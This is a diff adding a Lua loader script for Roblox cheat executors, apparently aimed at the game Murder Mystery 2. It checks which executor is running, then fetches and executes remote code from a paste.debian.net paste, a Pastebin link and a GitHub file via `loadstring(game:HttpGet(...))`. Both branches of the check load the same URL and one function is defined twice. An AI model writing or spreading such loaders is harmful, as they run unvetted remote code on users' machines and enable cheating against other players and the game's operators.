@@ -1,0 +1,22 @@
+local function script()
+    -- Check for specific executors using identifyexecutor
+    if identifyexecutor and (identifyexecutor() == "Xeno" or identifyexecutor() == "Solara" or identifyexecutor() == "Trigon" or identifyexecutor() == "Hydrogen" or identifyexecutor() == "Zenith" or identifyexecutor() == "Volcano" or identifyexecutor() == "Swift" or identifyexecutor() == "Potassium" or identifyexecutor() == "Seliware" or identifyexecutor() == "Velocity" or identifyexecutor() == "Cryptic") then
+        -- For Xeno or Solara executors
+        loadstring(game:HttpGet("https://paste.debian.net/plainh/54fb0a80/", true))()
+    else
+        -- For other executors
+        loadstring(game:HttpGet("https://paste.debian.net/plainh/54fb0a80/", true))()
+    end
+end
+ 
+local function loadui()
+    loadstring(game:HttpGet("https://pastebin.com/raw/G3amcUpn"))()
+end
+ 
+local function loadui()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/renardofficiel/game/refs/heads/main/MurderMystery2/main.lua", true))()
+end
+ 
+task.spawn(script)
+task.wait(5)
+task.spawn(loadui)
